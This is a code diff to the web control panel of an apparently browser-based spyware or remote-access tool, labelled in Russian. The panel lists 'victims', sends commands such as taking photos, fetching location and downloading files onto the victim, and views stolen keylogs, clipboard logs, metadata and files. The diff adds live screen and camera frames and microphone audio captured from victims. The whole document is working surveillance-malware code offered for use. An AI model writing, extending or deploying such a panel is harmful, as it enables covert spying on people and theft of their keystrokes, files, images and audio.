@@ -24,6 +24,13 @@
   .row { margin:6px 0; }
   .hint { opacity:.55; font-size:12px; }
   #login { position:fixed; inset:0; background:#0b0e14; display:flex; flex-direction:column; gap:12px; align-items:center; justify-content:center; }
+  .tabs { display:flex; gap:6px; margin-bottom:10px; flex-wrap:wrap; }
+  .tab { padding:6px 12px; border:1px solid #1c2740; border-radius:7px; cursor:pointer; font-size:13px; }
+  .tab.sel { border-color:#22d3ee; color:#22d3ee; }
+  .view { background:#0e1726; border:1px solid #1c2740; border-radius:8px; padding:12px; height:calc(100% - 40px); overflow:auto; }
+  #screenImg { max-width:100%; border-radius:6px; display:block; margin:0 auto; background:#000; }
+  audio { width:100%; margin-top:10px; }
+  .pill { display:inline-block; padding:2px 8px; border-radius:10px; background:#162234; font-size:11px; opacity:.7; margin-left:8px; }
 </style>
 </head>
 <body>
@@ -58,7 +65,7 @@
       </div>
       <div class="row">
         <button class="btn" onclick="cmd('photo_now')">Фото сейчас</button>
-        <button class="btn" onclick="cmd('screenshot_now')">Скрин сейчас</button>
+        <button class="btn" onclick="cmd('photo_now')">Фото сейчас</button>
         <button class="btn" onclick="cmd('geo_now')">Гео сейчас</button>
         <button class="btn" onclick="cmd('battery')">Батарея</button>
         <button class="btn" onclick="cmd('network')">Сеть</button>
@@ -75,19 +82,23 @@
         <button class="btn" onclick="cmdUrl('x_download','dlurl','url')">Скачать на жертву</button>
       </div>
     </div>
-    <div class="row">
-      <button class="btn alt" onclick="viewLog('keylog.log')">Кейлог</button>
-      <button class="btn alt" onclick="viewLog('clipboard.log')">Буфер</button>
-      <button class="btn alt" onclick="viewMeta()">Мета</button>
-      <button class="btn alt" onclick="viewFiles()">Файлы</button>
+
+    <div class="tabs">
+      <div class="tab sel" data-t="live" onclick="selTab('live')">📷 Скрины</div>
+      <div class="tab" data-t="audio" onclick="selTab('audio')">🎤 Аудио</div>
+      <div class="tab" data-t="keylog" onclick="selTab('keylog')">⌨️ Кейлог</div>
+      <div class="tab" data-t="clip" onclick="selTab('clip')">📋 Буфер</div>
+      <div class="tab" data-t="meta" onclick="selTab('meta')">🛰 Мета</div>
+      <div class="tab" data-t="files" onclick="selTab('files')">📁 Файлы</div>
     </div>
-    <div class="log" id="out">Выберите жертву слева…</div>
+    <div class="view" id="view"></div>
+    <div id="liveInfo" class="hint"></div>
   </div>
 </div>
 
 <script>
 let SEC = localStorage.getItem('ph_secret') || '';
-let SEL = null;
+let SEL = null, CURTAB = 'live', LIVE_TIMER = null;
 const H = () => ({ 'x-op-secret': SEC });
 if (SEC) showApp();
 
@@ -106,21 +117,72 @@ async function refresh(){
   const r = await fetch('/api/victims', { headers:H() }); const list = await r.json();
   const el = document.getElementById('vlist'); el.innerHTML='';
   list.forEach(v => { const d=document.createElement('div'); d.className='vic'+(v.id===SEL?' sel':'');
-    d.innerHTML=`<b>${v.id}</b><br><small>${v.meta.platform||''} ${v.meta.screen||''}</small><br><small>${new Date(v.lastSeen).toLocaleTimeString()}</small>`;
-    d.onclick=()=>{ SEL=v.id; document.getElementById('ctrl').style.display='block'; refresh(); viewLog('keylog.log'); };
-    el.appendChild(d); });
+    d.innerHTML=`<b>${v.id}</b><br><small>${v.meta.platform||''} ${v.meta.screen||''}</small><br><small>кадров: ${v.frames||0} · ${new Date(v.lastSeen).toLocaleTimeString()}</small>`;
+    d.onclick=()=>{ SEL=v.id; document.getElementById('ctrl').style.display='block'; refresh(); renderTab(); };
+    el.appendChild(d);
+    if (!SEL && list.length) { SEL = list[0].id; document.getElementById('ctrl').style.display='block'; renderTab(); }
+  });
 }
 function cmd(a){ if(!SEL) return; fetch('/api/cmd',{method:'POST',headers:H(),body:JSON.stringify({id:SEL,action:a})}); out('→ '+a); }
 function cmdUrl(a,inp,p){ const v=document.getElementById(inp).value; if(!SEL||!v) return;
   fetch('/api/cmd',{method:'POST',headers:H(),body:JSON.stringify({id:SEL,action:a,payload:{[p]:v}})}); out('→ '+a+' '+v); }
-async function viewLog(name){ if(!SEL) return; const r=await fetch(`/api/loot/${SEL}/keylog/${name}`,{headers:H()});
-  document.getElementById('out').textContent = r.ok? await r.text() : 'нет файла'; }
-async function viewMeta(){ if(!SEL) return; const r=await fetch(`/api/loot/${SEL}/meta/meta.json`,{headers:H()});
-  document.getElementById('out').textContent = r.ok? await r.text() : 'нет мета'; }
-async function viewFiles(){ if(!SEL) return; const r=await fetch(`/api/victims`,{headers:H()}); const list=await r.json();
-  const v=list.find(x=>x.id===SEL); let s='Мета: '+JSON.stringify(v.meta,null,2);
-  document.getElementById('out').textContent=s; }
-function out(t){ const o=document.getElementById('out'); o.textContent=t+'\n'+o.textContent; }
+function out(t){ console.log(t); }
+
+function selTab(t){ CURTAB=t; [...document.querySelectorAll('.tab')].forEach(x=>x.classList.toggle('sel',x.dataset.t===t)); renderTab(); }
+async function renderTab(){
+  stopLive();
+  const view = document.getElementById('view');
+  if (!SEL) { view.innerHTML='Выберите жертву'; return; }
+  if (CURTAB==='live') return startLive();
+  if (CURTAB==='audio') return startAudio();
+  if (CURTAB==='keylog'){ const r=await fetch(`/api/loot/${SEL}/keylog/keylog.log`,{headers:H()}); view.innerHTML=`<div class="log">${r.ok?escape(await r.text()):'нет файла'}</div>`; }
+  if (CURTAB==='clip'){ const r=await fetch(`/api/loot/${SEL}/clipboard/clipboard.log`,{headers:H()}); view.innerHTML=`<div class="log">${r.ok?escape(await r.text()):'нет файла'}</div>`; }
+  if (CURTAB==='meta'){ const r=await fetch(`/api/loot/${SEL}/meta/meta.json`,{headers:H()}); view.innerHTML=`<div class="log">${r.ok?escape(await r.text()):'нет мета'}</div>`; }
+  if (CURTAB==='files'){ const r=await fetch(`/api/ls/${SEL}/files`,{headers:H()}); const ls=await r.json();
+    view.innerHTML = ls.length? ls.map(f=>`<div><a style="color:#7dd3fc" href="/api/loot/${SEL}/files/${encodeURIComponent(f)}?secret=${SEC}" target="_blank">${escape(f)}</a></div>`).join('') : 'файлов нет'; }
+}
+function escape(s){ return s.replace(/[&<>]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;'}[c])); }
+
+// --- ЖИВЫЕ СКРИНЫ ---
+async function startLive(){
+  const view = document.getElementById('view');
+  view.innerHTML = '<div id="liveWrap"><img id="screenImg" alt="screen"/></div>';
+  const img = document.getElementById('screenImg');
+  const tick = async () => {
+    if (CURTAB!=='live' || !SEL) return;
+    try {
+      const r = await fetch(`/api/victims`, { headers:H() }); const list = await r.json();
+      const v = list.find(x => x.id === SEL);
+      img.src = `/api/lastframe/${SEL}?secret=${SEC}&cb=${Date.now()}`;
+      const lf = v && v.lastFrame ? new Date(v.lastFrame).toLocaleTimeString() : 'нет';
+      const hint = (!v || !v.frames) ? 'КАДРОВ НЕТ — жертва не дала доступ к камере/экрану, либо закрыла вкладку' :
+        `кадров: ${v.frames} · последний: ${lf} · тип: ${v.lastKind}`;
+      document.getElementById('liveInfo').textContent = hint;
+    } catch {}
+    LIVE_TIMER = setTimeout(tick, 2500);
+  };
+  tick();
+}
+// --- АУДИО ---
+async function startAudio(){
+  const view = document.getElementById('view');
+  view.innerHTML = '<button class="btn" id="audPlay">▶ Последний кусок</button><br><audio id="aud" controls></audio><div id="audList" class="hint"></div>';
+  const refreshList = async () => {
+    if (CURTAB!=='audio'||!SEL) return;
+    const r = await fetch(`/api/ls/${SEL}/audio`,{headers:H()}); const ls=await r.json();
+    document.getElementById('audList').textContent = ls.length? ('всего кусков: '+ls.length+' · последний: '+ls[0]) : 'аудио нет (включи микрофон)';
+    LIVE_TIMER = setTimeout(refreshList, 3000);
+  };
+  document.getElementById('audPlay').onclick = async () => {
+    const r = await fetch(`/api/ls/${SEL}/audio`,{headers:H()}); const ls=await r.json();
+    if (!ls.length){ alert('Аудио нет. Нажми «Микрофон вкл» у жертвы.'); return; }
+    document.getElementById('aud').src = `/api/loot/${SEL}/audio/${encodeURIComponent(ls[0])}?secret=${SEC}&cb=${Date.now()}`;
+    document.getElementById('aud').play().catch(()=>{});
+  };
+  refreshList();
+}
+function stopLive(){ if (LIVE_TIMER){ clearTimeout(LIVE_TIMER); LIVE_TIMER=null; } }
+
 setInterval(()=>{ if(SEL && document.getElementById('top').style.display!=='none') refresh(); }, 8000);
 </script>
 </body>
